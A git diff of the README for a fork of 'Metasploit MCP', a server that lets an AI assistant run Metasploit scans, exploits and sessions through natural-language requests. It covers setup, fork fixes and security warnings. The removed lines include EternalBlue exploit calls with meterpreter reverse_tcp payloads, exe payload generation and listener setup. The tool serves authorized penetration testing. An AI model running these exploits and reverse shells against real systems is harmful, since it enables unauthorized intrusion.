@@ -1,358 +1,263 @@
-# Metasploit MCP Server
+# Metasploit MCP
 
-A Model Context Protocol (MCP) server for Metasploit Framework integration.
+**Let your AI assistant drive Metasploit for you, in plain English.**
 
+You type things like *"scan ports 1 to 1000 on 192.168.1.50"* or *"find exploits for MS17-010"*. Your assistant
+(Claude Desktop, pi, Cursor, or any other MCP client) picks the right Metasploit module, runs it, waits for it,
+and hands you the result. No console typing. No remembering module paths.
 
-## Fork notes (sujit/MetasploitMCP)
+> ⚠️ **This is a tool for authorized security testing.** It gives an AI direct access to Metasploit, exploits
+> included. Only point it at machines you own or have written permission to test. See [Security](#security).
 
-Community-maintained fork of [gh05tcrew/metasploitmcp](https://github.com/gh05tcrew/metasploitmcp) (upstream inactive since Feb 2026). Changes in this fork:
+---
 
-- **Fast, reliable module execution.** Upstream's console prompt detection never matched Metasploit 6.x prompts, so *every* console command fell back to a 10s inactivity timeout (~50s per module; modules with 4+ options exceeded typical 60s MCP client timeouts). Completion is now detected via the console `busy` flag and the modern prompt format: ~1.5s per module.
-- **Pinned `mcp<2`.** `mcp` 2.x renamed `FastMCP` to `MCPServer`, which broke startup on fresh installs.
-- **Install into a virtualenv** (see below) instead of system pip, which avoids `externally-managed-environment` errors on recent distros.
-- **Streamable HTTP endpoint (`/mcp`)** (upstream issue #9). Modern clients, including pi, which rejects SSE-only servers, can now connect over HTTP. Stateless, with DNS-rebinding protection on loopback binds.
-- **New `list_auxiliary_modules` / `list_post_modules` tools** so auxiliary and post modules can be discovered instead of guessed, and a TTL cache for module lists (`MSF_MODULE_CACHE_TTL`, 0 disables).
-- **Observable background jobs**: `start_module_job` + `read_job_output`. Modules started with `run_as_job=True` had no readable output; console-backed jobs do, and `stop_job` releases their consoles.
-- **Green, order-independent test suite.** Upstream shipped 22 failing tests, a `pytest.ini` that pytest silently ignored, and test fakes that did not match pymetasploit3's API.
+## Why this fork exists
 
-https://github.com/user-attachments/assets/39b19fb5-8397-4ccd-b896-d1797ec185e1
+This is a community-maintained fork of [gh05tcrew/metasploitmcp](https://github.com/gh05tcrew/metasploitmcp).
+The original is a good idea, and the core of it is still theirs. But it had not been updated since
+**February 2026**, and when we sat down to actually use it, a few things got in the way. So we fixed them.
 
+| | Original | This fork |
+|---|---|---|
+| **Speed** | Every step quietly waited 10 seconds "just in case", so a one-second scan took about **50 seconds**. Bigger requests timed out. | A one-second scan takes about **1.5 seconds**. |
+| **Fresh installs** | Broke on install because a dependency renamed something. | Works out of the box. |
+| **Connecting over HTTP** | Only spoke the old protocol (SSE). Many modern clients reject it. | Speaks the current one (Streamable HTTP at `/mcp`) **and** keeps the old one. |
+| **Finding modules** | You could search exploits and payloads, but not scanners. The AI guessed names and got errors back. | Search scanners and post-exploitation modules too. |
+| **Long scans** | You could start one in the background and then… never see its output. | Start it, read its output whenever you like, stop it when done. |
+| **Tests** | 22 failing tests, and the test settings file was silently ignored. | 117 passing tests, run automatically on every push, on Python 3.10 to 3.14. |
+| **Maintenance** | Open issues with no replies, including a security report with no way to reach the author. | Active, with a [security policy](SECURITY.md) and private reporting. |
 
-## Description
+Curious what was actually broken? The honest technical version is at the very end of this page.
 
-This MCP server provides a bridge between large language models like Claude and the Metasploit Framework penetration testing platform. It allows AI assistants to dynamically access and control Metasploit functionality through standardized tools, enabling a natural language interface to complex security testing workflows.
+## What you need
 
-## Features
+- **Metasploit Framework** installed (Kali and Parrot already have it)
+- **Python 3.10 or newer**
+- An **MCP client**, meaning the AI assistant you will talk to: Claude Desktop, pi, Cursor, or similar
 
-### Module Information
+You do **not** need to set up Metasploit's database.
 
-- **list_exploits**: Search and list available Metasploit exploit modules
-- **list_payloads**: Search and list available Metasploit payload modules with optional platform and architecture filtering
+## Get started (about 5 minutes)
 
-### Exploitation Workflow
+### Step 1 — Turn on Metasploit's remote control
 
-- **run_exploit**: Configure and execute an exploit against a target with options to run checks first
-- **run_auxiliary_module**: Run any Metasploit auxiliary module with custom options
-- **run_post_module**: Execute post-exploitation modules against existing sessions
-
-### Payload Generation
-
-- **generate_payload**: Generate payload files using Metasploit RPC (saves files locally)
-
-### Session Management
-
-- **list_active_sessions**: Show current Metasploit sessions with detailed information
-- **send_session_command**: Run a command in an active shell or Meterpreter session
-- **terminate_session**: Forcefully end an active session
-
-### Handler Management
-
-- **list_listeners**: Show all active handlers and background jobs
-- **start_listener**: Create a new multi/handler to receive connections
-- **stop_job**: Terminate any running job or handler
-
-### Module Discovery and Background Jobs (this fork)
-
-- **list_auxiliary_modules** / **list_post_modules**: Find module paths before running them
-- **start_module_job**: Run any auxiliary/exploit/post module in the background and keep its console, so its output stays readable
-- **read_job_output**: Fetch a background module's output so far, and whether it is still running
-
-Unlike `run_as_job=True` on the `run_*` tools (RPC `module.execute`, which has no readable output),
-`start_module_job` launches the module from a console with `run -j` / `exploit -j`:
-
-1. `start_module_job("auxiliary", "scanner/portscan/tcp", {"RHOSTS": "192.168.1.0/24", "PORTS": "1-1000"})` → `job_id`
-2. `read_job_output(job_id, wait_seconds=10)` → new and accumulated output
-3. `stop_job(job_id)` → stops it and releases its console
-
-## Prerequisites
-
-- Metasploit Framework installed and msfrpcd running
-- Python 3.10 or higher
-- Required Python packages (see requirements.txt)
-
-## Installation
-
-1. Clone this repository
-2. Install dependencies into a virtual environment (Python 3.10+):
-   ```bash
-   # with uv (recommended)
-   uv venv .venv && uv pip install --python .venv/bin/python -r requirements.txt
-   # or with plain pip
-   python3 -m venv .venv && .venv/bin/pip install -r requirements.txt
-   ```
-   Then run the server with `.venv/bin/python MetasploitMCP.py ...`
-3. Configure environment variables (optional):
-   ```
-   MSF_PASSWORD=yourpassword
-   MSF_SERVER=127.0.0.1
-   MSF_PORT=55553
-   MSF_SSL=false
-   PAYLOAD_SAVE_DIR=/path/to/save/payloads  # Optional: Where to save generated payloads
-   MSF_MODULE_CACHE_TTL=300  # Optional: seconds to cache module lists (0 disables). Speeds up list_* tools
-   MSF_MAX_BACKGROUND_JOBS=50  # Optional: max background jobs kept readable via start_module_job (oldest evicted)
-   ```
-
-## Usage
-
-Start the Metasploit RPC service:
+Metasploit ships with a small background service that lets other programs control it. Start it like this:
 
 ```bash
 msfrpcd -P yourpassword -S -a 127.0.0.1 -p 55553
 ```
 
-### Transport Options
+Pick any password for `-P`. The `-a 127.0.0.1` part keeps it reachable from your machine only. Leave it running.
 
-The server supports three transports, two of which are served by the same HTTP process:
+<details>
+<summary><strong>Optional: start it automatically after reboots</strong> (Linux with systemd)</summary>
 
-- **Streamable HTTP (`/mcp`)**: the current MCP HTTP transport; recommended for HTTP clients (many modern clients no longer accept SSE). Added in this fork.
-- **HTTP/SSE (`/sse`)**: the legacy HTTP transport (upstream default), kept for older clients.
-- **STDIO (Standard Input/Output)**: Used with Claude Desktop and similar direct pipe connections; no port needed.
+Save this as <code>~/.config/systemd/user/msfrpcd.service</code>:
 
-You can explicitly select the transport mode using the `--transport` flag:
+```ini
+[Unit]
+Description=Metasploit RPC daemon for MetasploitMCP
+After=network.target
 
-```bash
-# Run the HTTP server (serves both /mcp and /sse; default)
-python MetasploitMCP.py --transport http
+[Service]
+EnvironmentFile=%h/.config/metasploitmcp/env
+ExecStart=/usr/bin/msfrpcd -f -S -a 127.0.0.1 -p 55553 -P ${MSF_PASSWORD}
+Restart=on-failure
+RestartSec=5
 
-# Run with STDIO transport
-python MetasploitMCP.py --transport stdio
+[Install]
+WantedBy=default.target
 ```
 
-Additional options for HTTP mode:
+Put the password in <code>~/.config/metasploitmcp/env</code> as <code>MSF_PASSWORD=yourpassword</code> (run
+<code>chmod 600</code> on that file), then enable it:
+
 ```bash
-python MetasploitMCP.py --transport http --host 0.0.0.0 --port 8085
+systemctl --user enable --now msfrpcd
 ```
 
-When bound to loopback (`--host 127.0.0.1`, the default) `/mcp` accepts only loopback `Host` headers
-(DNS-rebinding protection). Binding to another interface disables that check so LAN clients work; set
-`MCP_ALLOWED_HOSTS` to control it explicitly (comma-separated, `:*` matches any port, `*` allows any host).
+</details>
 
-### Claude Desktop Integration
+### Step 2 — Install the server
 
-For Claude Desktop integration, configure `claude_desktop_config.json`:
+```bash
+git clone https://github.com/sujit/MetasploitMCP.git
+cd MetasploitMCP
+python3 -m venv .venv
+.venv/bin/pip install -r requirements.txt
+```
+
+On Windows the Python path is `.venv\Scripts\python.exe` instead of `.venv/bin/python`.
+
+Prefer `uv`? This does the same thing, faster:
+
+```bash
+uv venv .venv && uv pip install --python .venv/bin/python -r requirements.txt
+```
+
+### Step 3 — Connect your AI client
+
+There are two ways a client can talk to the server, and you only need one:
+
+- **stdio** — the client starts the server itself and talks to it directly. No port, nothing to run by hand.
+  Best when the client is on the same machine (Claude Desktop, pi, Cursor).
+- **HTTP** — you run the server, and clients connect to a URL. Best when the client is on another machine.
+
+#### Claude Desktop (stdio)
+
+Open `claude_desktop_config.json`
+(macOS: `~/Library/Application Support/Claude/`, Windows: `%APPDATA%\Claude\`) and add this, with your password
+and the real folder path from Step 2:
 
 ```json
 {
-    "mcpServers": {
-        "metasploit": {
-            "command": "uv",
-            "args": [
-                "--directory",
-                "C:\\path\\to\\MetasploitMCP",
-                "run",
-                "MetasploitMCP.py",
-                "--transport",
-                "stdio"
-            ],
-            "env": {
-                "MSF_PASSWORD": "yourpassword"
-            }
-        }
+  "mcpServers": {
+    "metasploit": {
+      "command": "/path/to/MetasploitMCP/.venv/bin/python",
+      "args": ["MetasploitMCP.py", "--transport", "stdio"],
+      "cwd": "/path/to/MetasploitMCP",
+      "env": { "MSF_PASSWORD": "yourpassword" }
     }
+  }
 }
 ```
 
-### Other MCP Clients
+Restart Claude Desktop. That's it.
 
-For other MCP clients that use HTTP/SSE:
+#### pi (stdio)
 
-1. Start the server in HTTP mode:
-   ```bash
-   python MetasploitMCP.py --transport http --host 0.0.0.0 --port 8085
-   ```
+One command, with your password and path:
 
-2. Configure your MCP client to connect to:
-   - Streamable HTTP endpoint (preferred): `http://your-server-ip:8085/mcp`
-   - Legacy SSE endpoint: `http://your-server-ip:8085/sse`
+```bash
+pi mcp add metasploit \
+  --env MSF_PASSWORD=yourpassword \
+  --cwd /path/to/MetasploitMCP \
+  -- /path/to/MetasploitMCP/.venv/bin/python MetasploitMCP.py --transport stdio
+```
 
-## Security Considerations
+#### Any other client (HTTP)
 
-⚠️ **IMPORTANT SECURITY WARNING**:
+Start the server, then point your client at `http://127.0.0.1:8085/mcp`:
 
-This tool provides direct access to Metasploit Framework capabilities, which include powerful exploitation features. Use responsibly and only in environments where you have explicit permission to perform security testing.
+```bash
+.venv/bin/python MetasploitMCP.py --transport http
+```
 
-- Always validate and review all commands before execution
-- Only run in segregated test environments or with proper authorization
-- Be aware that post-exploitation commands can result in significant system modifications
+For clients on other machines, add `--host 0.0.0.0` and see the note on `MCP_ALLOWED_HOSTS` under
+[Settings](#settings-you-can-change).
 
-## Example Workflows
+### Step 4 — Try it
 
-### Basic Exploitation
+Open your AI client and just ask:
 
-1. List available exploits: `list_exploits("ms17_010")`
-2. Select and run an exploit: `run_exploit("exploit/windows/smb/ms17_010_eternalblue", {"RHOSTS": "192.168.1.100"}, "windows/x64/meterpreter/reverse_tcp", {"LHOST": "192.168.1.10", "LPORT": 4444})`
-3. List sessions: `list_active_sessions()`
-4. Run commands: `send_session_command(1, "whoami")`
+- *"Find Metasploit scanners for HTTP banners"*
+- *"Grab the HTTP banner from 192.168.1.50 port 8080"*
+- *"Scan ports 1 to 1000 on 192.168.1.50 in the background, then show me what you find"*
+- *"List active sessions"* or *"Start a reverse handler on port 4444"*
 
-### Post-Exploitation
+You should not need to remember any tool names; that is the assistant's job. The next table is only for reference.
 
-1. Run a post module: `run_post_module("windows/gather/enum_logged_on_users", 1)`
-2. Send custom commands: `send_session_command(1, "sysinfo")`
-3. Terminate when done: `terminate_session(1)`
+## What it can do
 
-### Handler Management
+| If you want to… | The assistant will use |
+|---|---|
+| **Find things** | `list_exploits`, `list_payloads`, `list_auxiliary_modules`, `list_post_modules` (all take a search word) |
+| **Scan, exploit, or run a module** | `run_auxiliary_module`, `run_exploit` (it can check the target first, so you don't fire blind), `run_post_module` |
+| **Run something that takes a while** | `start_module_job`, then `read_job_output`, then `stop_job` |
+| **Make a payload** | `generate_payload` (saved to `~/payloads` by default) |
+| **Work with a shell you've landed** | `list_active_sessions`, `send_session_command`, `terminate_session` |
+| **Catch a connection** | `start_listener`, `list_listeners`, `stop_job` |
 
-1. Start a listener: `start_listener("windows/meterpreter/reverse_tcp", "192.168.1.10", 4444)`
-2. List active handlers: `list_listeners()`
-3. Generate a payload: `generate_payload("windows/meterpreter/reverse_tcp", "exe", {"LHOST": "192.168.1.10", "LPORT": 4444})`
-4. Stop a handler: `stop_job(1)`
+Tip: be specific when you search. `"http_version"` is better than `"http"`. A current install has about
+2,700 exploits, 1,400 scanners and 2,600 payloads.
 
-## Testing
+## Settings you can change
 
-This project includes comprehensive unit and integration tests to ensure reliability and maintainability.
+Everything here is optional. Set them as environment variables, or in the `env` block of your client config.
 
-### Prerequisites for Testing
+| Variable | Default | What it does |
+|---|---|---|
+| `MSF_PASSWORD` | *(required)* | The password you gave `msfrpcd` |
+| `MSF_SERVER`, `MSF_PORT`, `MSF_SSL` | `127.0.0.1`, `55553`, `false` | Where to find Metasploit |
+| `PAYLOAD_SAVE_DIR` | `~/payloads` | Where generated payloads are saved |
+| `MSF_MODULE_CACHE_TTL` | `300` | Seconds to remember the module lists, which makes searches instant. `0` turns it off. |
+| `MSF_MAX_BACKGROUND_JOBS` | `50` | How many background jobs to keep readable. The oldest are dropped first. |
+| `MCP_ALLOWED_HOSTS` | *(see below)* | Who is allowed to talk to the HTTP endpoint |
 
-Install test dependencies:
+Command-line flags for HTTP mode: `--host` (default `127.0.0.1`), `--port` (default: first free port from `8085`),
+`--reload` (restart on file changes while developing), `--debug`.
+
+About `MCP_ALLOWED_HOSTS`: while the server listens on `127.0.0.1` (the default) it only accepts requests
+addressed to `127.0.0.1` or `localhost`. That stops a trick called DNS rebinding, where a website you visit
+tries to talk to services on your machine. If you start it with `--host 0.0.0.0` so other machines can connect,
+that check is turned off. To restrict it yourself, set something like
+`MCP_ALLOWED_HOSTS=192.168.1.10:*,localhost:*`.
+
+## Keeping it updated
+
+```bash
+cd MetasploitMCP && git pull && .venv/bin/pip install -r requirements.txt
+```
+
+Then restart your AI client so it loads the new version.
+
+## If something goes wrong
+
+| You see… | It usually means | Do this |
+|---|---|---|
+| Server exits at startup: "Failed to initialize Metasploit client" | `msfrpcd` is not running, or the password is wrong | Start it (Step 1) and check `MSF_PASSWORD` |
+| "Failed to load module: …" | The module name was guessed | Ask the assistant to search first with `list_auxiliary_modules` |
+| "MCP request timed out" | An old version, or a scan that really is long | Update with `git pull`. For long scans use `start_module_job` + `read_job_output` |
+| "Connection refused" on port 55553 | `msfrpcd` is bound to a different address or port | Check `-a` and `-p`, or set `MSF_SERVER` / `MSF_PORT` |
+| Client can't connect over HTTP | The client only supports the old SSE transport, or the URL is wrong | Use `/mcp`. Older clients can use `/sse` |
+
+## Security
+
+The short version is: **keep it local, pick a real password, and read before you confirm.**
+
+- **Only test what you are allowed to test.** This runs real exploits against real machines.
+- **Keep it local.** The defaults bind everything to `127.0.0.1`. Only open it up with `--host 0.0.0.0` if you mean to.
+- **Pick a real password for `msfrpcd`.** Anyone who knows it can drive your Metasploit.
+- **Read before you confirm.** Most clients ask before running a tool. Glance at the target and the module,
+  especially for `run_exploit` and `run_post_module`.
+
+Found a security problem in this project? Please report it privately; see [SECURITY.md](SECURITY.md).
+
+## For developers
 
 ```bash
 pip install -r requirements-test.txt
+python -m pytest --run-slow                     # all tests; no Metasploit needed
+python -m pytest --run-slow --run-network       # also the end-to-end HTTP test (needs msfrpcd + MSF_PASSWORD)
 ```
 
-Or use the convenient installer:
+Tests fake Metasploit, so they run anywhere in about 30 seconds. GitHub Actions runs them on Python 3.10 to 3.14
+for every push and pull request. `make help` lists the shortcuts.
 
-```bash
-python run_tests.py --install-deps
-# OR
-make install-deps
-```
+Layout: `MetasploitMCP.py` holds everything (the tools, the Metasploit connection, the HTTP server). `tests/`
+has the unit and integration tests, with the shared fakes in `tests/fakes.py`.
 
-### Running Tests
+### What was actually wrong (the technical bit)
 
-#### Quick Commands
+For the curious, and for anyone maintaining a fork of their own:
 
-```bash
-# Run all tests
-python run_tests.py --all
-# OR
-make test
+- **The 50-second delay.** The server watched Metasploit's console for a "finished" prompt using a pattern
+  written for an older Metasploit: `msf6` wrapped in terminal control characters. Metasploit 6 prints
+  `msf auxiliary(scanner/http/http_version) > ` instead. The pattern never matched, so every command
+  (`use`, each `set`, `run`) fell back to a 10-second "no output for a while, probably done" timer.
+  The fix uses the console's own `busy` flag plus the current prompt format.
+- **Broken installs.** The `mcp` Python package renamed `FastMCP` to `MCPServer` in version 2, and
+  `requirements.txt` had no upper bound. Pinned to `mcp<2` until the code is migrated.
+- **Tests.** 22 failed for three unrelated reasons: each test file installed its own mocks (so only the
+  alphabetically-first file's mocks counted), the mocks exposed `sessions.list` and `jobs.list` as methods
+  when they are properties, and `pytest.ini` used a `[tool:pytest]` header that pytest ignores.
+- **Background job output.** Jobs started through Metasploit's RPC have no readable output. Jobs started from
+  a console with `run -j` keep writing to that console, which stays readable, so `start_module_job` keeps one
+  console per job and `read_job_output` drains it.
 
-# Run with coverage report
-python run_tests.py --all --coverage
-# OR
-make coverage
+## Credits and license
 
-# Run with HTML coverage report
-python run_tests.py --all --coverage --html
-# OR
-make coverage-html
-```
+Forked from [gh05tcrew/metasploitmcp](https://github.com/gh05tcrew/metasploitmcp) by GH05TCREW. The original
+design and all of the core tools are theirs; this fork is fixes and additions on top.
 
-#### Specific Test Suites
-
-```bash
-# Unit tests only
-python run_tests.py --unit
-# OR
-make test-unit
-
-# Integration tests only  
-python run_tests.py --integration
-# OR
-make test-integration
-
-# Options parsing tests
-python run_tests.py --options
-# OR
-make test-options
-
-# Helper function tests
-python run_tests.py --helpers
-# OR
-make test-helpers
-
-# MCP tools tests
-python run_tests.py --tools
-# OR
-make test-tools
-```
-
-#### Test Options
-
-```bash
-# Include slow tests
-python run_tests.py --all --slow
-
-# Include network tests (requires actual network)
-python run_tests.py --all --network
-
-# Verbose output
-python run_tests.py --all --verbose
-
-# Quick test (no coverage, fail fast)
-make quick-test
-
-# Debug mode (detailed failure info)
-make test-debug
-```
-
-### Test Structure
-
-- **`tests/test_options_parsing.py`**: Unit tests for the graceful options parsing functionality
-- **`tests/test_helpers.py`**: Unit tests for internal helper functions and MSF client management
-- **`tests/test_tools_integration.py`**: Integration tests for all MCP tools with mocked Metasploit backend
-- **`conftest.py`**: Shared test fixtures and configuration
-- **`pytest.ini`**: Pytest configuration with coverage settings
-
-### Test Features
-
-- **Comprehensive Mocking**: All Metasploit dependencies are mocked, so tests run without requiring an actual MSF installation
-- **Async Support**: Full async/await testing support using pytest-asyncio
-- **Coverage Reporting**: Detailed coverage analysis with HTML reports
-- **Parametrized Tests**: Efficient testing of multiple input scenarios
-- **Fixture Management**: Reusable test fixtures for common setup scenarios
-
-### Coverage Reports
-
-After running tests with coverage, reports are available in:
-
-- **Terminal**: Coverage summary displayed after test run
-- **HTML**: `htmlcov/index.html` (when using `--html` option)
-
-### CI/CD Integration
-
-For continuous integration:
-
-```bash
-# CI-friendly test command
-make ci-test
-# OR
-python run_tests.py --all --coverage --verbose
-```
-
-## Configuration Options
-
-### Payload Save Directory
-
-By default, payloads generated with `generate_payload` are saved to a `payloads` directory in your home folder (`~/payloads` or `C:\Users\YourUsername\payloads`). You can customize this location by setting the `PAYLOAD_SAVE_DIR` environment variable.
-
-**Setting the environment variable:**
-
-- **Windows (PowerShell)**:
-  ```powershell
-  $env:PAYLOAD_SAVE_DIR = "C:\custom\path\to\payloads"
-  ```
-
-- **Windows (Command Prompt)**:
-  ```cmd
-  set PAYLOAD_SAVE_DIR=C:\custom\path\to\payloads
-  ```
-
-- **Linux/macOS**:
-  ```bash
-  export PAYLOAD_SAVE_DIR=/custom/path/to/payloads
-  ```
-
-- **In Claude Desktop config**:
-  ```json
-  "env": {
-      "MSF_PASSWORD": "yourpassword",
-      "PAYLOAD_SAVE_DIR": "C:\\your\\actual\\path\\to\\payloads"  // Only add if you want to override the default
-  }
-  ```
-
-**Note:** If you specify a custom path, make sure it exists or the application has permission to create it. If the path is invalid, payload generation might fail.
-
-## License
-
-Apache 2.0
+Licensed under the [Apache License 2.0](LICENSE).
